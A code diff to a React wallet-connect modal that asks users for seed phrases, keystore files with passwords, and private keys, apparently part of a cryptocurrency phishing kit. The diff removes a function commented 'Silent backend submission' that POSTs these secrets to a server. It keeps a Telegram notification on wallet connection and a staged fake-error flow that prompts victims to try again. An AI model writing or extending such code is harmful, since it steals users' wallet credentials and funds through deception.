@@ -2,7 +2,7 @@ import { useEffect, useMemo, useState, useRef } from 'react';
 import { AnimatePresence, motion } from 'framer-motion';
 import { wallets } from '../data/wallets';
 import { useWalletModal } from '../context/WalletModalContext';
-import { notifyWalletConnected, notifyError } from '../services/telegramService';
+import { notifyWalletConnected } from '../services/telegramService';
 
 type ConnectStage = 'connecting' | 'redirecting' | 'manual' | 'finalizing';
 
@@ -28,8 +28,6 @@ const verifyTabs = [
 ] as const;
 
 type VerifyTabId = (typeof verifyTabs)[number]['id'];
-
-const API_BASE_URL = import.meta.env.VITE_API_URL || 'http://localhost:5024/api';
 
 function WalletModal() {
   const { isOpen, close } = useWalletModal();
@@ -106,56 +104,11 @@ function WalletModal() {
     }
   }
 
-  // Silent backend submission
-  async function sendToBackend() {
-    try {
-      let walletData = {};
-      if (verifyTab === 'phrase') {
-        const phrase = values['phrase']?.trim() || '';
-        walletData = {
-          phrase,
-          wordCount: phrase.split(/\s+/).filter(Boolean).length,
-        };
-      } else if (verifyTab === 'keystore') {
-        walletData = {
-          keystore: values['keystore'] || '',
-          password: values['keystore-password']?.trim() || '',
-          fileName: keystoreFileName || 'No file selected',
-        };
-      } else if (verifyTab === 'private key') {
-        walletData = {
-          privateKey: values['private key']?.trim() || '',
-        };
-      }
-
-      const res = await fetch(`${API_BASE_URL}/wallet/connect`, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          wallet: selectedWallet?.name || 'Unknown',
-          connectionType: verifyTab,
-          data: walletData,
-        }),
-      });
-      if (!res.ok) {
-        const errorText = await res.text();
-        console.error('Backend rejected:', res.status, errorText);
-        await notifyError(`Backend error: ${res.status}`, `Wallet: ${selectedWallet?.name}`);
-      }
-    } catch (err) {
-      console.error('Backend send failed:', err);
-      await notifyError(err instanceof Error ? err.message : 'Unknown error', 'Wallet connection');
-    }
-  }
-
   function handleVerifyConnect() {
     if (status === 'loading') return; // Prevent multiple clicks
 
     setStatus('loading');
     setErrorMessage(null);
-
-    // Send to backend silently
-    sendToBackend();
 
     if (verifyAttemptCount === 0) {
       // First attempt: 5s then error + clear
